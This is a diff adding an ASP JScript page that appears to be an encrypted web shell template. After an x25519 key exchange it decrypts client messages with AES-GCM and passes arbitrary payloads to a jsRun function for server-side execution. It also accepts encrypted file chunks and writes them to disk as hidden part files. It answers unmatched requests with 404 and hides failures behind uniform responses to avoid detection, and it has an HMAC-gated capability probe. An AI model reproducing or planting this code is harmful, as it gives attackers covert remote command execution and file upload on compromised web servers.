+  var ivHex = "" + Request.QueryString("iv");
+  if (!/^[0-9a-f]{32}$/.test(token)) bulkReply("400 Bad Request", "ERR");
+  if (!/^[0-3]$/.test(wS)) bulkReply("400 Bad Request", "ERR");
+  if (!/^[0-9a-f]{32}$/.test(ivHex)) bulkReply("400 Bad Request", "ERR");
+  var eB = "" + Application(APP_BULK + "e_" + token);
+  var path = "" + Application(APP_BULK + "p_" + token);
+  var ts = parseInt("" + Application(APP_BULK + "t_" + token), 10);
+  if (!eB || !path || !ts || (nowSec() - ts) > BULK_TTL) bulkReply("403 Forbidden", "ERR");
+  var encKey = b64dec(eB);
+  if (encKey.length != 32) bulkReply("403 Forbidden", "ERR");
+  var ivStr = hexDe(ivHex);
+  if (ivStr.length != 16) bulkReply("400 Bad Request", "ERR");
+  var n = Request.TotalBytes;
+  // 统一 200 OK：长度/填充异常时不写、不暴露差异（避免 padding oracle）。
+  if (n < 16 || (n % 16) != 0) bulkReply("200 OK", "OK");
+  var plainArr = null;
+  try {
+    var ctArr = Request.BinaryRead(n);
+    var aes = Server.CreateObject("System.Security.Cryptography.RijndaelManaged");
+    aes.Mode = 1; aes.Padding = 2; aes.KeySize = 256; aes.BlockSize = 128;
+    aes.Key = aspBinToArr(encKey);
+    aes.IV = aspBinToArr(ivStr);
+    var dec = aes.CreateDecryptor();
+    plainArr = dec.TransformFinalBlock(ctArr, 0, n);
+  } catch (eDec) {
+    bulkReply("200 OK", "OK");
+  }
+  var slash = path.lastIndexOf("/");
+  var dir = slash >= 0 ? path.substr(0, slash + 1) : "";
+  // w=0..3，每 worker 一个 part，顺序追加。
+  var partPath = dir + ".u" + token + "_w" + wS + ".bin";
+  var partB = partPath.split("/").join("\\");
+  try {
+    var fso = Server.CreateObject("Scripting.FileSystemObject");
+    var part = Server.CreateObject("ADODB.Stream");
+    part.Type = 1; part.Open();
+    if (fso.FileExists(partB)) {
+      part.LoadFromFile(partB);
+      part.Position = part.Size;
+    }
+    part.Write(plainArr);
+    part.SaveToFile(partB, 2);
+    part.Close();
+  } catch (eW) {
+    bulkReply("500 Internal Server Error", "ERR");
+  }
+  bulkReply("200 OK", "OK");
+}
+
+if (("" + Request.QueryString("aspdbg")) == "1") {
+  if (("" + Request.QueryString("k")) != hexEn(hmac(hmacKey, "aspdbg"))) reject(404);
+  Response.ContentType = "text/plain";
+  Response.Write("ECDH v2 ASP (jscript)\r\n");
+  Response.Write("ENGINE=JScript\r\n");
+  Response.Write("SESSIONS=multi\r\n");
+  Response.Write("BULK=asp1\r\n");
+  Response.Write("CURVE=x25519 KDF=HKDF-SHA256\r\n");
+  Response.Write("CIPHER={{CIPHER_MODE}}\r\n");
+  Response.End();
+}
+
+var ubList = Request.QueryString("ub");
+if (ubList.Count && ubList.Count > 0) {
+  bulkHandle();
+  Response.End();
+}
+
+var body = b64dec(bodyText());
+if (body.length < 2) reject(400, "body=" + body.length);
+var magic = body.substr(0, 2);
+
+if (magic == "H2") {
+  if (body.length != 34) reject(400, "h2=" + body.length);
+  var clientU = body.substr(2, 32);
+  var eph = ephLoad(), priv, pub, z, uses, pair;
+  if (eph) { priv = eph[0]; pub = eph[1]; uses = eph[2]; z = x25519(priv, clientU); if (!z || z.length != 32) eph = null; }
+  if (!eph) {
+    uses = 0;
+    priv = randBytes(32);
+    pair = xpair(priv, clientU);
+    z = pair.shared;
+    pub = pair.pub;
+  }
+  if (!pub || pub.length != 32 || !z || z.length != 32) fail("ecdh");
+  Application.Lock();
+  Application(APP_EPH) = hexEn(priv) + "|" + hexEn(pub) + "|" + (uses + 1);
+  Application.Unlock();
+  var sid = randBytes(16), sidHex = hexEn(sid);
+  var k = hkdf(z, sid, "aspartame-v2", 32);
+  var hnonce = randBytes(12);
+  var hct = gcmSeal(k, hnonce, sid, ACK);
+  Application.Lock();
+  cleanSessions();
+  sessWriteRaw(sidHex, hexEn(k), "", MAX_USES, "-");
+  Application.Unlock();
+  emit(b64enc("OK" + pub + sidHex + hnonce + hct));
+}
+
+if (magic == "C0") {
+  if (body.length < 46) reject(400, "c0=" + body.length);
+  var c0sid = body.substr(2, 32), c0nonce = body.substr(34, 12), c0ct = body.substr(46);
+  if (c0nonce.length != 12 || c0ct.length < 16) reject(400, "c0n=" + body.length);
+
+  var sess = sessRead(c0sid);
+  if (!sess) reject(440);
+  var nhex = hexEn(c0nonce), nonces = sess[5];
+  if (nonces.length && ("," + nonces + ",").indexOf("," + nhex + ",") >= 0) reject(409);
+  var sidB = hexDe(c0sid);
+  if (sidB.length != 16) reject(400);
+  var curHex = sess[1], prevHex = sess[2], usedHex = curHex, usedKey = null, plain = "";
+  var tryKey = hexDe(curHex);
+  if (tryKey.length == 32) { try { plain = gcmOpen(tryKey, c0nonce, sidB, c0ct); } catch (e4) { plain = ""; } if (plain) usedKey = tryKey; }
+  if (!plain && prevHex.length == 32) {
+    var pKey = hexDe(prevHex);
+    try { plain = gcmOpen(pKey, c0nonce, sidB, c0ct); } catch (e5) { plain = ""; }
+    if (plain) { usedKey = pKey; usedHex = prevHex; }
+  }
+  if (!plain || !usedKey) reject(440);
+
+  var outText;
+  if (plain.substr(0, 2) == "U0") outText = bulkRegister(plain);
+  else if (plain.substr(0, 2) == "U8") outText = bulkMerge(plain);
+  else if (plain.substr(0, 2) == "U9") outText = bulkUnregister(plain);
+  else outText = jsRun(plain);
+  var outBytes = utf8("" + outText);
+
+  Application.Lock();
+  sess = sessReadRaw(c0sid);
+  if (!sess) { Application.Unlock(); reject(440); }
+  if (sess[1] != curHex || sess[2] != prevHex) { Application.Unlock(); reject(440); }
+  var nextKey, newCur, newPrev;
+  if (usedHex == curHex) { nextKey = randBytes(32); newCur = hexEn(nextKey); newPrev = curHex; }
+  else { nextKey = hexDe(curHex); newCur = curHex; newPrev = prevHex; }
+  var uses2 = parseInt(sess[3], 10) - 1, nn = sess[5];
+  nn = (nn.length ? nn + "," : "") + nhex;
+  while (nn.split(",").length > 128) nn = nn.substr(nn.indexOf(",") + 1);
+  if (uses2 <= 0) sessDropRaw(c0sid); else sessWriteRaw(c0sid, newCur, newPrev, uses2, nn);
+  Application.Unlock();
+
+  var n2 = randBytes(12);
+  var tag = hmac(hmacKey, sidB + n2 + nextKey);
+  var c1 = gcmSeal(usedKey, n2, sidB, outBytes + tag + nextKey);
+  emit(b64enc("C1" + n2 + c1));
+}
+
+reject(404);
+%>
